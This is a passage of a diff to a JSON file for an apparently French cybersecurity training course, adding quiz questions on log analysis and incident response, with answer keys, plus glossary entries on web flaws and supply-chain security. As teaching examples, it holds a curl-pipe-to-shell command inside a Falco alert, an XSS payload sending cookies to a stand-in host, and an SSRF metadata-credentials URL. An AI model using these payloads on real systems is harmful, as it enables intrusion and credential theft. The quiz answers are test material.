+        "reponse-incident"
+      ]
+    },
+    {
+      "id": "q-secde-005",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "debutant",
+      "enonce": "Que fait l'outil Lynis ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Il chiffre les disques"
+        },
+        {
+          "id": "b",
+          "texte": "Il remplace le pare-feu"
+        },
+        {
+          "id": "c",
+          "texte": "Il audite la configuration de sécurité d'un serveur Linux et propose des améliorations"
+        },
+        {
+          "id": "d",
+          "texte": "Il déploie des conteneurs"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Il donne un indice de durcissement et une liste de suggestions.",
+      "explication_erreur": "C'est un outil d'audit, il ne modifie rien seul.",
+      "termes_lexique": [
+        "durcissement"
+      ]
+    },
+    {
+      "id": "q-secde-006",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "intermediaire",
+      "enonce": "Que montre cet extrait de journal ?",
+      "extrait": {
+        "langage": "log",
+        "code": "Dec 15 02:11:03 web01 sshd[4410]: Failed password for root from 203.0.113.45 port 51122 ssh2\nDec 15 02:11:04 web01 sshd[4412]: Failed password for root from 203.0.113.45 port 51130 ssh2\nDec 15 02:11:04 web01 sshd[4414]: Failed password for admin from 203.0.113.45 port 51134 ssh2\n… (842 lignes similaires en 3 minutes)"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Une mise à jour du serveur"
+        },
+        {
+          "id": "b",
+          "texte": "Un utilisateur qui a oublié son mot de passe"
+        },
+        {
+          "id": "c",
+          "texte": "Un problème de disque"
+        },
+        {
+          "id": "d",
+          "texte": "Une attaque par force brute SSH depuis une même adresse"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Bloque l'adresse (CrowdSec, fail2ban) et passe SSH en clé uniquement, sans connexion root.",
+      "explication_erreur": "842 essais en 3 minutes sur root et admin, c'est un robot.",
+      "termes_lexique": [
+        "siem",
+        "durcissement"
+      ]
+    },
+    {
+      "id": "q-secde-007",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "intermediaire",
+      "enonce": "Quel réglage SSH ferme la porte à ces attaques ?",
+      "extrait": {
+        "langage": "ini",
+        "code": "# /etc/ssh/sshd_config.d/durcir.conf\nPermitRootLogin ???\nPasswordAuthentication ???"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "PermitRootLogin no et PasswordAuthentication no"
+        },
+        {
+          "id": "b",
+          "texte": "PermitRootLogin yes et PasswordAuthentication yes"
+        },
+        {
+          "id": "c",
+          "texte": "Changer seulement le port en 2222"
+        },
+        {
+          "id": "d",
+          "texte": "PermitRootLogin yes et PasswordAuthentication no"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Connexion par clé uniquement, sans compte root direct : la force brute sur mot de passe devient inutile.",
+      "explication_erreur": "Changer de port réduit le bruit mais n'est pas une protection.",
+      "termes_lexique": [
+        "durcissement",
+        "ssh"
+      ]
+    },
+    {
+      "id": "q-secde-008",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "intermediaire",
+      "enonce": "Que signale cette alerte Falco ?",
+      "extrait": {
+        "langage": "log",
+        "code": "Notice A shell was spawned in a container with an attached terminal\n(user=root container=api-7d9f image=registry.exemple.fr/api:1.4.2\n shell=sh parent=runc cmdline=sh -c curl -s http://198.51.100.7/x.sh | sh)"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Un redémarrage normal"
+        },
+        {
+          "id": "b",
+          "texte": "Quelqu'un exécute un script téléchargé dans un conteneur de production : il faut isoler le pod et enquêter"
+        },
+        {
+          "id": "c",
+          "texte": "Un health check"
+        },
+        {
+          "id": "d",
+          "texte": "Une mise à jour de l'image"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Un conteneur applicatif n'a pas à ouvrir de shell ni à télécharger de scripts. Garde une copie du pod pour l'analyse.",
+      "explication_erreur": "Les probes et mises à jour ne lancent pas de shell interactif qui télécharge du code.",
+      "termes_lexique": [
+        "falco",
+        "reponse-incident"
+      ]
+    },
+    {
+      "id": "q-secde-009",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "intermediaire",
+      "enonce": "Quels événements est-il le plus important de journaliser sur un serveur ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Uniquement les erreurs de l'application"
+        },
+        {
+          "id": "b",
+          "texte": "Les fonds d'écran des utilisateurs"
+        },
+        {
+          "id": "c",
+          "texte": "Connexions, commandes sudo, créations de comptes et changements de droits"
+        },
+        {
+          "id": "d",
+          "texte": "Rien, cela ralentit le serveur"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Ce sont les traces d'un accès, d'une élévation de privilèges et d'une persistance.",
+      "explication_erreur": "Les erreurs applicatives ne montrent pas qui s'est connecté ni ce qu'il a fait.",
+      "termes_lexique": [
+        "siem"
+      ]
+    },
+    {
+      "id": "q-secde-010",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "intermediaire",
+      "enonce": "Pourquoi synchroniser l'heure (NTP) de tous les serveurs est-il important en sécurité ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Pour que les sauvegardes soient plus petites"
+        },
+        {
+          "id": "b",
+          "texte": "Pour accélérer TLS"
+        },
+        {
+          "id": "c",
+          "texte": "Ce n'est pas utile"
+        },
+        {
+          "id": "d",
+          "texte": "Pour reconstituer la chronologie d'une attaque en croisant les journaux de plusieurs machines"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Un décalage de quelques minutes rend la corrélation fausse ou impossible.",
+      "explication_erreur": "L'heure ne change pas la taille des sauvegardes. Elle compte aussi pour TLS, mais la raison ici est l'enquête.",
+      "termes_lexique": [
+        "siem"
+      ]
+    },
+    {
+      "id": "q-secde-011",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "intermediaire",
+      "enonce": "Que révèle cette sortie de Lynis ?",
+      "extrait": {
+        "langage": "sortie",
+        "code": "  Hardening index : 58 [###########         ]\n  Suggestions:\n  * Disable root login over SSH [SSH-7408]\n  * Install a PAM module for password strength testing [AUTH-9262]\n  * Enable process accounting [ACCT-9622]"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Le serveur est moyennement durci ; il faut appliquer les suggestions puis relancer pour mesurer le progrès"
+        },
+        {
+          "id": "b",
+          "texte": "Le serveur est piraté"
+        },
+        {
+          "id": "c",
+          "texte": "Lynis a échoué"
+        },
+        {
+          "id": "d",
+          "texte": "Le score est parfait"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "L'indice sert à suivre les progrès, pas à viser 100 à tout prix.",
+      "explication_erreur": "Lynis audite la configuration ; il ne détecte pas une intrusion en cours.",
+      "termes_lexique": [
+        "durcissement"
+      ]
+    },
+    {
+      "id": "q-secde-012",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "intermediaire",
+      "enonce": "Une clé d'API a été publiée par erreur sur un dépôt GitHub public. Dans quel ordre agir ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Supprimer le fichier et continuer"
+        },
+        {
+          "id": "b",
+          "texte": "Révoquer la clé, vérifier dans les journaux si elle a été utilisée, la remplacer, puis nettoyer le dépôt"
+        },
+        {
+          "id": "c",
+          "texte": "Rendre le dépôt privé et considérer l'affaire close"
+        },
+        {
+          "id": "d",
+          "texte": "Attendre de voir si quelqu'un l'utilise"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Des robots scannent GitHub en continu : la clé est compromise en quelques minutes.",
+      "explication_erreur": "Supprimer ou cacher le fichier ne retire pas la clé des copies déjà faites.",
+      "termes_lexique": [
+        "reponse-incident",
+        "secret"
+      ]
+    },
+    {
+      "id": "q-secde-013",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "avance",
+      "enonce": "Que suggèrent ces journaux de l'API cloud ?",
+      "extrait": {
+        "langage": "json",
+        "code": "{\"time\":\"03:02\",\"user\":\"ci-deploy\",\"action\":\"ListBuckets\",\"ip\":\"185.220.101.4\"}\n{\"time\":\"03:03\",\"user\":\"ci-deploy\",\"action\":\"GetObject\",\"bucket\":\"sauvegardes\",\"count\":4812}\n{\"time\":\"03:09\",\"user\":\"ci-deploy\",\"action\":\"CreateAccessKey\",\"target\":\"admin-backup\"}"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Un déploiement normal de nuit"
+        },
+        {
+          "id": "b",
+          "texte": "Une sauvegarde planifiée"
+        },
+        {
+          "id": "c",
+          "texte": "Les identifiants de la CI sont utilisés depuis une adresse inconnue pour lister, exfiltrer, puis créer une clé de persistance"
+        },
+        {
+          "id": "d",
+          "texte": "Une erreur d'horodatage"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Révoque les clés de ci-deploy et la nouvelle clé admin-backup, bloque l'adresse et lance la réponse à incident.",
+      "explication_erreur": "Un pipeline ne lit pas 4 812 sauvegardes depuis une adresse Tor et ne crée pas de clés pour un autre compte.",
+      "termes_lexique": [
+        "siem",
+        "reponse-incident",
+        "iam"
+      ]
+    },
+    {
+      "id": "q-secde-014",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "avance",
+      "enonce": "Pourquoi ne faut-il pas éteindre ni réinstaller tout de suite une machine compromise ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Parce que c'est interdit par la loi"
+        },
+        {
+          "id": "b",
+          "texte": "Parce que la réinstallation coûte cher"
+        },
+        {
+          "id": "c",
+          "texte": "Parce que l'attaquant pourrait se vexer"
+        },
+        {
+          "id": "d",
+          "texte": "On perdrait la mémoire vive et les traces nécessaires pour comprendre l'entrée et l'étendue de l'attaque"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "On isole du réseau, on copie mémoire, disques et journaux, puis on reconstruit depuis une source saine.",
+      "explication_erreur": "Sans comprendre l'entrée, l'attaquant revient par le même chemin sur la machine réinstallée.",
+      "termes_lexique": [
+        "reponse-incident"
+      ]
+    },
+    {
+      "id": "q-secde-015",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "avance",
+      "enonce": "Une bonne alerte de sécurité contient quoi, en plus du déclencheur ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Le contexte (machine, compte, gravité) et un lien vers le runbook qui dit quoi faire"
+        },
+        {
+          "id": "b",
+          "texte": "Un message en majuscules"
+        },
+        {
+          "id": "c",
+          "texte": "La liste de tous les journaux du jour"
+        },
+        {
+          "id": "d",
+          "texte": "Rien d'autre"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "La personne d'astreinte doit pouvoir agir à 3 h du matin sans deviner.",
+      "explication_erreur": "Trop d'informations brutes noient l'essentiel ; trop peu forcent à chercher.",
+      "termes_lexique": [
+        "siem",
+        "reponse-incident"
+      ]
+    },
+    {
+      "id": "q-secde-016",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "avance",
+      "enonce": "Que doit faire une entreprise française si un incident expose des données personnelles de clients ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Rien si l'incident est corrigé"
+        },
+        {
+          "id": "b",
+          "texte": "Notifier la CNIL dans les 72 heures, et informer les personnes si le risque pour elles est élevé"
+        },
+        {
+          "id": "c",
+          "texte": "Prévenir uniquement l'hébergeur"
+        },
+        {
+          "id": "d",
+          "texte": "Attendre une plainte"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "C'est une obligation du RGPD ; le runbook doit prévoir qui s'en charge.",
+      "explication_erreur": "La correction technique ne dispense pas de la notification.",
+      "termes_lexique": [
+        "reponse-incident"
+      ]
+    },
+    {
+      "id": "q-secde-017",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "avance",
+      "enonce": "Quel est le but d'un postmortem sans reproches après un incident ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Désigner un coupable"
+        },
+        {
+          "id": "b",
+          "texte": "Clôturer l'incident le plus vite possible"
+        },
+        {
+          "id": "c",
+          "texte": "Comprendre les causes et améliorer le système, en encourageant chacun à dire ce qui s'est passé"
+        },
+        {
+          "id": "d",
+          "texte": "Remplacer les journaux"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "On cherche les failles de processus et d'outils, et on suit les actions décidées.",
+      "explication_erreur": "Chercher un coupable pousse à cacher les erreurs, et l'incident se reproduit.",
+      "termes_lexique": [
+        "reponse-incident"
+      ]
+    },
+    {
+      "id": "q-secde-018",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-detection",
+      "difficulte": "avance",
+      "enonce": "Comment détecter qu'un déploiement en production n'est pas passé par le pipeline ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "C'est impossible"
+        },
+        {
+          "id": "b",
+          "texte": "Compter les commits"
+        },
+        {
+          "id": "c",
+          "texte": "Regarder la charge CPU"
+        },
+        {
+          "id": "d",
+          "texte": "Alerter sur les modifications faites par un autre compte que celui de la CI, et sur les images non signées refusées à l'admission"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Les journaux d'audit de Kubernetes ou du cloud montrent qui a modifié quoi.",
+      "explication_erreur": "Le nombre de commits ou le CPU ne disent rien de l'origine d'un déploiement.",
+      "termes_lexique": [
+        "siem",
+        "signature-artefacts"
+      ]
     }
   ],
   "lexique": [
@@ -38634,6 +42866,359 @@
         "pod",
         "probe"
       ]
+    },
+    {
+      "id": "triade-dic",
+      "terme": "Triade DIC (CIA)",
+      "en_bref": "Les trois choses qu'on protège : la disponibilité, l'intégrité et la confidentialité.",
+      "analogie": "Un coffre de banque : il doit s'ouvrir aux heures prévues, l'argent ne doit pas changer, et seuls les clients y accèdent.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Disponibilité : le service est accessible quand il le faut. Intégrité : l'information n'est modifiée que par qui en a le droit. Confidentialité : elle n'est lue que par qui en a le droit. En anglais : Confidentiality, Integrity, Availability. On y ajoute souvent la traçabilité.",
+      "role_cicd": "Chaque contrôle du pipeline protège une de ces propriétés : une signature protège l'intégrité, un secret masqué la confidentialité, un déploiement progressif la disponibilité.",
+      "exemple": "Fuite de base clients → confidentialité ; prix modifié → intégrité ; DDoS → disponibilité",
+      "voir_aussi": [
+        "menace-risque",
+        "defense-profondeur"
+      ]
+    },
+    {
+      "id": "menace-risque",
+      "terme": "Menace, vulnérabilité et risque",
+      "en_bref": "Une vulnérabilité est une faiblesse, une menace peut l'exploiter, le risque combine probabilité et impact.",
+      "analogie": "Une fenêtre ouverte (vulnérabilité), un cambrioleur dans le quartier (menace), et ce que tu as à perdre (impact).",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Vulnérabilité : faiblesse d'un système. Menace : acteur ou événement qui peut l'exploiter. Attaque : exploitation effective. Risque : probabilité × impact. On traite un risque en le réduisant, le transférant, l'évitant ou l'acceptant en connaissance de cause.",
+      "role_cicd": "Le risque sert à décider quoi bloquer dans le pipeline et quoi mettre dans le backlog.",
+      "exemple": "Risque = probabilité (élevée) × impact (critique) → à traiter en premier",
+      "voir_aussi": [
+        "triade-dic",
+        "cve"
+      ]
+    },
+    {
+      "id": "defense-profondeur",
+      "terme": "Défense en profondeur",
+      "en_bref": "Superposer plusieurs protections indépendantes pour qu'une seule faille ne suffise pas.",
+      "analogie": "Un château fort : douves, remparts, porte, garde, donjon.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Principe qui combine des couches de nature différente : réseau (pare-feu), identité (MFA), application (validation), données (chiffrement), détection (journaux, alertes). Chaque couche suppose que la précédente peut tomber.",
+      "role_cicd": "Le pipeline ajoute plusieurs couches : revue de code, scans, signature, politique d'admission, surveillance.",
+      "exemple": "pare-feu + MFA + requêtes paramétrées + chiffrement + alertes",
+      "voir_aussi": [
+        "moindre-privilege",
+        "zero-trust"
+      ]
+    },
+    {
+      "id": "zero-trust",
+      "terme": "Zero Trust",
+      "en_bref": "Ne jamais faire confiance par défaut, même au réseau interne : chaque accès est authentifié et vérifié.",
+      "analogie": "Un immeuble où chaque porte demande ton badge, pas seulement l'entrée.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Modèle de sécurité qui abandonne la confiance fondée sur l'emplacement réseau. Chaque requête est authentifiée (identité forte), autorisée selon le contexte (appareil, rôle) et chiffrée, avec le moindre privilège.",
+      "role_cicd": "La CI s'authentifie au cloud par OIDC avec des identifiants temporaires au lieu d'une clé permanente ; les services se parlent en mTLS.",
+      "exemple": "Accès à l'outil interne via un proxy d'identité, plus de VPN « tout ouvert »",
+      "voir_aussi": [
+        "defense-profondeur",
+        "moindre-privilege",
+        "oidc-jwt"
+      ]
+    },
+    {
+      "id": "mitre-attack",
+      "terme": "MITRE ATT&CK",
+      "en_bref": "Un catalogue public des tactiques et techniques utilisées par les attaquants.",
+      "analogie": "Le livre des tactiques de l'équipe adverse, pour préparer sa défense.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Base de connaissances organisée en tactiques (objectifs : accès initial, persistance, élévation de privilèges, exfiltration…) et en techniques numérotées (T1110 : force brute). Elle sert à évaluer ce que l'on détecte et à décrire un incident.",
+      "role_cicd": "Les règles de détection (Falco, SIEM) sont souvent étiquetées avec leur technique ATT&CK.",
+      "exemple": "T1078 Comptes valides · T1110 Force brute · T1059 Interpréteur de commandes",
+      "voir_aussi": [
+        "siem",
+        "menace-risque"
+      ]
+    },
+    {
+      "id": "owasp-top-10",
+      "terme": "OWASP Top 10",
+      "en_bref": "La liste de référence des dix risques les plus courants des applications web.",
+      "analogie": "Le palmarès des erreurs que les cambrioleurs exploitent le plus souvent.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Classement publié par l'OWASP à partir de données réelles. L'édition 2025 commence par le contrôle d'accès cassé et les mauvaises configurations, et inclut injections, failles de la chaîne d'approvisionnement, cryptographie défaillante, authentification défaillante et mauvaise gestion des erreurs.",
+      "role_cicd": "Les règles SAST et DAST sont classées selon ces catégories, ce qui aide à prioriser les résultats.",
+      "exemple": "A01 Contrôle d'accès cassé · A03 Chaîne d'approvisionnement · A05 Injection",
+      "voir_aussi": [
+        "injection",
+        "controle-acces",
+        "xss"
+      ]
+    },
+    {
+      "id": "controle-acces",
+      "terme": "Contrôle d'accès cassé (IDOR)",
+      "en_bref": "L'application ne vérifie pas que tu as le droit d'accéder à l'objet demandé.",
+      "analogie": "Un hôtel où ta carte ouvre aussi la chambre d'à côté si tu changes le numéro.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Faille où l'autorisation manque ou est contournable : changer un identifiant dans l'URL (IDOR), appeler une route d'administration, modifier son rôle dans une requête. La vérification doit se faire côté serveur, pour chaque objet, et refuser par défaut.",
+      "role_cicd": "Des tests automatisés vérifient qu'un utilisateur A reçoit 403 sur les ressources de B.",
+      "exemple": "GET /api/factures/1043 → 200 alors que la facture appartient à un autre client",
+      "voir_aussi": [
+        "owasp-top-10",
+        "moindre-privilege"
+      ]
+    },
+    {
+      "id": "injection",
+      "terme": "Injection (SQL, commande)",
+      "en_bref": "Une saisie de l'utilisateur est interprétée comme du code par la base ou le shell.",
+      "analogie": "Remplir un chèque en écrivant « et vider le compte » dans la case du montant.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Faille où une donnée externe est concaténée dans une requête SQL, une commande shell ou une expression. Elle permet de lire, modifier ou supprimer des données, voire d'exécuter des commandes. Parades : requêtes paramétrées, ORM, listes blanches, pas de shell avec des entrées externes.",
+      "role_cicd": "Le SAST repère les concaténations dangereuses ; le DAST envoie des charges d'injection à l'application.",
+      "exemple": "cur.execute(\"SELECT * FROM users WHERE id = %s\", (uid,))",
+      "voir_aussi": [
+        "owasp-top-10",
+        "sast"
+      ]
+    },
+    {
+      "id": "xss",
+      "terme": "XSS (Cross-Site Scripting)",
+      "en_bref": "Du JavaScript injecté par un attaquant s'exécute dans le navigateur d'une autre personne.",
+      "analogie": "Un message piégé sur un panneau d'affichage, qui agit dès qu'on le lit.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Faille où une donnée non échappée est affichée dans une page : stockée (commentaire), reflétée (paramètre d'URL) ou dans le DOM. L'attaquant vole la session ou agit au nom de la victime. Parades : échappement à l'affichage, Content-Security-Policy, cookies HttpOnly.",
+      "role_cicd": "Le DAST teste les champs avec des charges XSS ; l'en-tête CSP se vérifie dans la configuration du serveur.",
+      "exemple": "<script>fetch('https://pirate.example/?c='+document.cookie)</script>",
+      "voir_aussi": [
+        "owasp-top-10",
+        "injection"
+      ]
+    },
+    {
+      "id": "ssrf",
+      "terme": "SSRF (Server-Side Request Forgery)",
+      "en_bref": "L'attaquant fait appeler par ton serveur une adresse qu'il choisit, souvent interne.",
+      "analogie": "Demander au gardien de l'immeuble d'aller chercher un colis… dans le bureau du directeur.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Faille où le serveur récupère une URL fournie par l'utilisateur (aperçu de lien, import d'image). L'attaquant vise des services internes, notamment l'API de métadonnées du cloud (169.254.169.254) qui fournit des identifiants. Parades : liste blanche de destinations, blocage des adresses internes, IMDSv2.",
+      "role_cicd": "La configuration IaC impose IMDSv2 et filtre le trafic sortant des applications.",
+      "exemple": "?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+      "voir_aussi": [
+        "owasp-top-10",
+        "iam"
+      ]
+    },
+    {
+      "id": "hachage",
+      "terme": "Hachage",
+      "en_bref": "Une empreinte à sens unique d'une donnée : impossible de revenir en arrière.",
+      "analogie": "Une empreinte digitale : elle identifie la personne mais ne permet pas de la reconstruire.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Fonction qui produit une empreinte de taille fixe (SHA-256). Elle vérifie l'intégrité d'un fichier. Pour les mots de passe, on utilise un hachage lent et salé (Argon2id, bcrypt, scrypt) ; MD5 et SHA-1 sont cassés pour la sécurité.",
+      "role_cicd": "Les images sont référencées par leur digest sha256, et les téléchargements vérifiés avec sha256sum.",
+      "exemple": "sha256sum terraform_1.9.0_linux_amd64.zip",
+      "voir_aussi": [
+        "chiffrement",
+        "signature-artefacts"
+      ]
+    },
+    {
+      "id": "chiffrement",
+      "terme": "Chiffrement symétrique et asymétrique",
+      "en_bref": "Rendre une donnée illisible sans la bonne clé ; réversible, contrairement au hachage.",
+      "analogie": "Symétrique : une seule clé pour fermer et ouvrir le cadenas. Asymétrique : une boîte aux lettres où tout le monde dépose, mais seul le propriétaire ouvre.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Symétrique (AES-GCM) : une clé partagée, rapide, pour les données. Asymétrique (RSA, ECDSA, Ed25519) : une paire publique/privée, pour échanger des clés et signer. TLS les combine. Au repos, on chiffre les disques et sauvegardes ; en transit, on utilise TLS.",
+      "role_cicd": "Les clés sont stockées dans un KMS ou un gestionnaire de secrets, et tournent régulièrement.",
+      "exemple": "openssl enc -aes-256-gcm -pbkdf2 -in dump.sql -out dump.sql.enc",
+      "voir_aussi": [
+        "tls",
+        "hachage",
+        "gestionnaire-secrets"
+      ]
+    },
+    {
+      "id": "mfa",
+      "terme": "MFA (authentification multifacteur)",
+      "en_bref": "Prouver son identité avec au moins deux éléments de nature différente.",
+      "analogie": "Retirer de l'argent : la carte (ce que tu as) et le code (ce que tu sais).",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Combine ce que l'on sait (mot de passe), ce que l'on possède (téléphone, clé de sécurité) et ce que l'on est (empreinte). Les clés FIDO2 et passkeys résistent au phishing ; les codes par SMS sont les plus faibles.",
+      "role_cicd": "Le MFA est obligatoire sur les comptes GitLab, cloud et registre qui peuvent déclencher un déploiement.",
+      "exemple": "Mot de passe + clé FIDO2 sur le compte administrateur du cloud",
+      "voir_aussi": [
+        "oidc-jwt",
+        "iam"
+      ]
+    },
+    {
+      "id": "oidc-jwt",
+      "terme": "OIDC et jetons JWT",
+      "en_bref": "OIDC délègue la connexion à un fournisseur d'identité, qui renvoie un jeton JWT signé.",
+      "analogie": "Un bracelet de festival : remis à l'entrée après contrôle, il est vérifié à chaque scène sans redemander ta pièce d'identité.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "OpenID Connect s'appuie sur OAuth 2.0. Le fournisseur (Keycloak, Entra ID, GitLab) authentifie l'utilisateur et émet un JWT : en-tête, contenu (iss, sub, aud, exp) et signature. Le contenu est seulement encodé en Base64 : il est lisible. Le service doit vérifier la signature, l'émetteur, l'audience et l'expiration.",
+      "role_cicd": "La CI présente son jeton OIDC au cloud pour obtenir des identifiants temporaires, sans clé stockée dans les variables.",
+      "exemple": "id_tokens: { AWS_TOKEN: { aud: sts.amazonaws.com } }",
+      "voir_aussi": [
+        "mfa",
+        "iam",
+        "zero-trust"
+      ]
+    },
+    {
+      "id": "threat-modeling",
+      "terme": "Threat modeling (STRIDE)",
+      "en_bref": "Chercher les menaces sur un schéma du système, avant d'écrire le code.",
+      "analogie": "Faire le tour de sa maison avec un plan pour repérer les fenêtres mal fermées.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Atelier où l'on dessine les flux de données et les frontières de confiance, puis où l'on cherche les menaces. STRIDE en donne six catégories : Spoofing (usurpation), Tampering (altération), Repudiation, Information disclosure (fuite), Denial of service, Elevation of privilege.",
+      "role_cicd": "Chaque menace retenue devient une tâche, une exigence ou un test automatisé dans le pipeline.",
+      "exemple": "Flux navigateur → API : Spoofing ? → MFA + jetons courts",
+      "voir_aussi": [
+        "menace-risque",
+        "defense-profondeur"
+      ]
+    },
+    {
+      "id": "dast",
+      "terme": "DAST (test dynamique)",
+      "en_bref": "Attaquer l'application qui tourne pour trouver ses failles, comme le ferait un pirate.",
+      "analogie": "Essayer toutes les portes d'un bâtiment de l'extérieur, sans lire les plans.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Analyse « boîte noire » d'une application en fonctionnement : l'outil (OWASP ZAP, Nuclei) envoie des requêtes piégées et observe les réponses. Il trouve des problèmes de configuration et d'exécution que le SAST ne voit pas, mais seulement sur les pages qu'il atteint.",
+      "role_cicd": "Le DAST se lance en préproduction, sur un environnement éphémère ou de recette, jamais sur la production sans accord.",
+      "exemple": "docker run -t zaproxy/zap-stable zap-baseline.py -t https://recette.exemple.fr",
+      "voir_aussi": [
+        "sast",
+        "owasp-top-10"
+      ]
+    },
+    {
+      "id": "scan-iac",
+      "terme": "Scan d'infrastructure as code",
+      "en_bref": "Vérifier les fichiers Terraform, Kubernetes ou Docker avant de créer l'infrastructure.",
+      "analogie": "Relire le plan de la maison avant de couler le béton.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Des outils comme Checkov, Trivy config ou KICS lisent les fichiers d'IaC et signalent les mauvaises configurations : bucket public, groupe de sécurité ouvert à 0.0.0.0/0, chiffrement désactivé, conteneur root.",
+      "role_cicd": "Le scan tourne sur chaque merge request qui touche l'infrastructure ; les exceptions sont justifiées dans le code.",
+      "exemple": "checkov -d infra/ --compact",
+      "voir_aussi": [
+        "sast",
+        "scan-vulnerabilites"
+      ]
+    },
+    {
+      "id": "sbom",
+      "terme": "SBOM",
+      "en_bref": "La liste de tous les composants d'un logiciel, avec leurs versions.",
+      "analogie": "La liste des ingrédients sur un emballage : en cas d'alerte allergène, on sait tout de suite quels produits retirer.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Software Bill of Materials, au format CycloneDX ou SPDX, généré par Syft ou Trivy. Il permet de savoir en minutes si une nouvelle CVE touche un produit, et de vérifier les licences.",
+      "role_cicd": "La CI produit un SBOM à chaque build, l'attache à l'image signée et l'envoie dans Dependency-Track.",
+      "exemple": "syft registry.exemple.fr/api:1.4.2 -o cyclonedx-json > sbom.json",
+      "voir_aussi": [
+        "analyse-dependances",
+        "signature-artefacts",
+        "cve"
+      ]
+    },
+    {
+      "id": "signature-artefacts",
+      "terme": "Signature d'artefacts (Cosign, SLSA)",
+      "en_bref": "Signer une image ou un binaire pour prouver qui l'a construit et qu'il n'a pas changé.",
+      "analogie": "Le sceau de cire sur une lettre : on sait qui l'envoie et qu'elle n'a pas été ouverte.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "Cosign, du projet Sigstore, signe une image par son digest, avec une clé ou sans clé grâce à l'identité OIDC de la CI. SLSA définit des niveaux de garantie sur le processus de build et sa provenance. À l'admission, Kyverno refuse les images non signées.",
+      "role_cicd": "La dernière étape du build signe l'image ; le cluster vérifie la signature avant de la lancer.",
+      "exemple": "cosign verify registry.exemple.fr/api@sha256:… --certificate-oidc-issuer https://gitlab.com",
+      "voir_aussi": [
+        "sbom",
+        "kyverno",
+        "hachage"
+      ]
+    },
+    {
+      "id": "cvss-epss",
+      "terme": "CVSS, EPSS et KEV",
+      "en_bref": "Trois indicateurs pour décider quelle vulnérabilité corriger en premier.",
+      "analogie": "Le triage aux urgences : la gravité compte, mais aussi la probabilité que ça empire vite.",
+      "categorie": "Sécurité",
+      "module_id": "cybersecurite",
+      "definition": "CVSS note la gravité technique de 0 à 10. EPSS estime la probabilité d'exploitation dans les 30 jours. Le catalogue KEV de la CISA liste les failles exploitées dans la nature. On combine les trois avec le contexte : composant exposé, réellement utilisé, données sensibles.",
